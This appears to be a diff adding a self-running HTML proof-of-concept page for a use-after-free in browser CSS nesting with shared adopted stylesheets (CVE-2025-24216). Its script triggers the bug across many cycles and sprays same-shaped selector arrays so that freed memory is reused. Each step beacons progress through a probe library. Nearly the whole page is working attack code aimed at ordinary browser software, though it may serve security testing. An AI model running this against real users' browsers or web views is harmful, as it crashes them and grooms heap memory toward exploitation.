@@ -1,0 +1,286 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>14.40 CSS nesting + adopted stylesheet UAF</title>
+<style>
+  body{background:#0e1014;color:#d6dae2;font:14px/1.55 ui-monospace,Consolas,monospace;margin:0;padding:20px;max-width:960px}
+  h1{font-size:16px;color:#7fd1ae;margin:0 0 4px}
+  p.sub{color:#6c7686;margin:0 0 12px;font-size:12px}
+  button{background:#1a2230;color:#cfe4dc;border:1px solid #2c3a4c;padding:8px 14px;border-radius:4px;font:inherit;cursor:pointer}
+  #out,#log{white-space:pre-wrap;font-size:12px;color:#9aa4b2;border-top:1px solid #232833;padding-top:10px;margin-top:12px}
+  #stage{position:absolute;left:-9999px;top:0;width:10px;height:10px}
+</style>
+</head>
+<body>
+<h1>CSS nesting + shared adopted stylesheet</h1>
+<p class="sub">
+  One <code>CSSStyleSheet</code> holding a nested <code>:has()</code> rule, adopted into both
+  <code>document</code> and a shadow root. Nesting resolution rewrites the sheet's selector
+  lists once per tree; the vulnerable build has no "already resolved" bit and no reset on
+  mutation, so the second pass works on selectors the first pass already replaced.
+  <br>CVE-2025-24216 / bug 284055. Every step beacons before it runs, so a dead web view
+  points at the last step recorded.
+</p>
+<button id="run">run</button>
+<div id="out"></div>
+<div id="log"></div>
+<div id="stage"></div>
+
+<script src="lib/probe.js"></script>
+<script>
+(function () {
+  "use strict";
+
+  var R = window.R.init("28-css-nesting-adopted-uaf");
+  var stage = document.getElementById("stage");
+  var out = document.getElementById("out");
+
+  var cycles = 120;
+  var m = /[?&]cycles=(\d+)/.exec(location.search);
+  if (m) cycles = Math.max(1, Math.min(2000, parseInt(m[1], 10)));
+
+  /* Sheet bodies. All put a nested rule (and a conditional group) under a style rule,
+     which is what makes RuleSetBuilder::resolveSelectorListWithNesting run. */
+  var VARIANTS = [
+    { name: "bare", text: "* { :has(.foo) { color: rgb(1, 2, 3); } }" },
+    { name: "child", text: "div { :has(> .foo) { color: rgb(4, 5, 6); } }" },
+    { name: "amp", text: "body { & .foo { color: rgb(7, 8, 9); } }" },
+    { name: "nested-has", text: "* { :has(.foo):has(.bar) { color: rgb(10, 11, 12); } }" },
+    { name: "layer", text: "@layer a { * { :has(.foo) { color: rgb(13, 14, 15); } } }" },
+    { name: "media", text: "* { @media all { :has(.foo) { color: rgb(16, 17, 18); } } }" },
+    { name: "scope", text: ":scope { :has(.foo) { color: rgb(19, 20, 21); } }" }
+  ];
+
+  var live = [];          /* keep every sheet and host reachable - no GC rescue */
+  var hosts = [];
+
+  function force(el) {
+    /* Style recalc + matching both happen synchronously on these reads. */
+    var a = el.offsetWidth;
+    var b = el.getBoundingClientRect().width;
+    var c = getComputedStyle(el).color;
+    return a + b + c.length;
+  }
+
+  function makeHost() {
+    var host = document.createElement("div");
+    host.setAttribute("data-h", "h" + hosts.length);
+    stage.appendChild(host);
+    var root = null;
+    try { root = host.attachShadow({ mode: "open" }); } catch (e) {
+      R.event("attachShadow-fail", { err: String(e && e.message).slice(0, 80) });
+    }
+    if (root) {
+      var probeEl = document.createElement("span");
+      probeEl.className = "foo";
+      root.appendChild(probeEl);
+    }
+    hosts.push({ host: host, root: root });
+    return hosts[hosts.length - 1];
+  }
+
+  function adopt(target, sheet) {
+    /* push() on the ObservableArray is what the upstream test does. */
+    if (target.adoptedStyleSheets) target.adoptedStyleSheets.push(sheet);
+  }
+
+  function unadopt(target, sheet) {
+    if (!target.adoptedStyleSheets) return;
+    var keep = [];
+    for (var i = 0; i < target.adoptedStyleSheets.length; i++) {
+      if (target.adoptedStyleSheets[i] !== sheet) keep.push(target.adoptedStyleSheets[i]);
+    }
+    target.adoptedStyleSheets = keep;
+  }
+
+  function detect() {
+    var d = { hasSheet: !!window.CSSStyleSheet, adoptDoc: !!(document.adoptedStyleSheets) };
+    if (d.hasSheet) {
+      var s = new CSSStyleSheet();
+      try {
+        s.replaceSync("* { :has(.foo) { color: green; } }");
+        d.nestingParsed = s.cssRules.length === 1 &&
+          s.cssRules[0].cssRules && s.cssRules[0].cssRules.length === 1;
+        d.topSelector = s.cssRules[0].selectorText || "";
+      } catch (e) {
+        d.nestingParsed = false;
+        d.err = String(e && e.message).slice(0, 100);
+      }
+    }
+    d.shadow = false;
+    try {
+      var t = document.createElement("div");
+      d.shadow = !!t.attachShadow({ mode: "open" });
+    } catch (e) {}
+    R.event("detect", d);
+    return d;
+  }
+
+  function churn(i) {
+    /* Allocate and free selector arrays with the same shape as the shared sheet's,
+       so the document tree's dangling RuleData lands on reused heap rather than on
+       untouched freed bytes. */
+    for (var k = 0; k < 8; k++) {
+      var ch = makeHost();
+      if (!ch.root) continue;
+      var s = new CSSStyleSheet();
+      try {
+        s.replaceSync("* { :has(.c" + ((i + k) & 3) + ") { color: rgb(40, 41, 42); } }");
+      } catch (e) {
+        continue;
+      }
+      adopt(ch.root, s);
+      live.push(s);
+      force(ch.host);
+      var e = document.createElement("b");
+      e.className = "c" + ((i + k) & 3);
+      ch.root.appendChild(e);
+      force(e);
+    }
+  }
+
+  function cycle(i) {
+    var v = VARIANTS[i % VARIANTS.length];
+    var step = function (tag, extra) {
+      R.event("c" + i + ":" + v.name + ":" + tag, extra || null);
+    };
+
+    var h = makeHost();
+    var sheet = new CSSStyleSheet();
+    step("fresh", { cyc: i, shadow: !!h.root });
+
+    try { sheet.replaceSync(v.text); } catch (e) {
+      step("parse-fail", { err: String(e && e.message).slice(0, 80) });
+      return;
+    }
+    live.push(sheet);
+    step("parsed", { rules: sheet.cssRules.length });
+
+    adopt(document, sheet);
+    if (h.root) adopt(h.root, sheet);
+    step("adopted", {
+      doc: document.adoptedStyleSheets.length,
+      shadow: h.root ? h.root.adoptedStyleSheets.length : -1
+    });
+
+    /* First resolution pass: document tree. */
+    var div = document.createElement("div");
+    div.className = "foo";
+    document.body.appendChild(div);
+    live.push(div);
+    force(document.body);
+    force(div);
+    step("doc-recalc", { color: getComputedStyle(div).color });
+
+    /* Second resolution pass: shadow tree, same sheet. This is the build that
+       replaces the shared sheet's selector array; the document tree's RuleData now
+       points at selectors that were deleted underneath it. */
+    if (h.root) {
+      force(h.root.host);
+      var inner = h.root.firstChild;
+      if (inner) { force(inner); step("shadow-recalc", { color: getComputedStyle(inner).color }); }
+    }
+
+    /* The window the upstream test lives in: match the document again before any
+       mutation rebuilds its rule set. Churn same-shape selector arrays first so the
+       freed memory is actually reused rather than left readable. */
+    step("cross-match-start");
+    churn(i);
+    div.className = "foo";
+    force(div);
+    step("cross-match-color", { color: getComputedStyle(div).color });
+
+    var extra = document.createElement("span");
+    extra.className = "foo";
+    document.body.appendChild(extra);
+    live.push(extra);
+    force(extra);
+    step("cross-match-append", { color: getComputedStyle(extra).color });
+
+    document.body.classList.toggle("t" + (i & 1));
+    force(document.body);
+    step("cross-match-body", { color: getComputedStyle(div).color });
+
+    /* Mutation resets nothing in the vulnerable build. */
+    step("mutate");
+    try {
+      if (i % 3 === 0) {
+        sheet.replaceSync(v.text.replace("rgb(", "rgb( 0,"));
+      } else if (i % 3 === 1) {
+        sheet.insertRule("* { :has(.baz) { color: rgb(30, 31, 32); } }", sheet.cssRules.length);
+      } else {
+        if (sheet.cssRules.length) sheet.deleteRule(sheet.cssRules.length - 1);
+      }
+    } catch (e) {
+      step("mutate-fail", { err: String(e && e.message).slice(0, 80) });
+    }
+
+    force(document.body);
+    if (h.root) force(h.root.host);
+    step("post-mutate-recalc");
+
+    /* Detach and reattach: another pass over the same selector lists. */
+    unadopt(document, sheet);
+    if (h.root) unadopt(h.root, sheet);
+    force(document.body);
+    adopt(document, sheet);
+    if (h.root) adopt(h.root, sheet);
+    force(document.body);
+    if (h.root) force(h.root.host);
+    step("readopt");
+
+    /* Drop the document copy; the shadow copy now owns the sheet alone. */
+    unadopt(document, sheet);
+    force(document.body);
+    if (h.root) force(h.root.host);
+    step("doc-only-drop");
+
+    div.className = "foo bar";
+    force(div);
+    step("class-toggle");
+
+    /* Bound memory: keep only the last few hosts. */
+    if (hosts.length > 6) {
+      var old = hosts.shift();
+      if (old.host.parentNode) old.host.parentNode.removeChild(old.host);
+    }
+  }
+
+  function run() {
+    var d = detect();
+    if (!d.hasSheet || !d.adoptDoc) {
+      R.event("unsupported", d);
+      out.textContent = "adoptedStyleSheets not available: " + JSON.stringify(d);
+      return;
+    }
+    var i = 0;
+    function tick() {
+      if (i >= cycles) {
+        R.event("done", { cycles: cycles, sheets: live.length });
+        out.textContent = "done: " + cycles + " cycles, " + live.length + " sheet refs held";
+        return;
+      }
+      try {
+        cycle(i);
+      } catch (e) {
+        R.event("cycle-throw", { i: i, err: String(e && e.message).slice(0, 140) });
+        i++;
+        setTimeout(tick, 0);
+        return;
+      }
+      i++;
+      out.textContent = "cycle " + i + " / " + cycles;
+      setTimeout(tick, 0);
+    }
+    out.textContent = "starting";
+    tick();
+  }
+
+  document.getElementById("run").addEventListener("click", run);
+  run();
+})();
+</script>
+</body>
+</html>
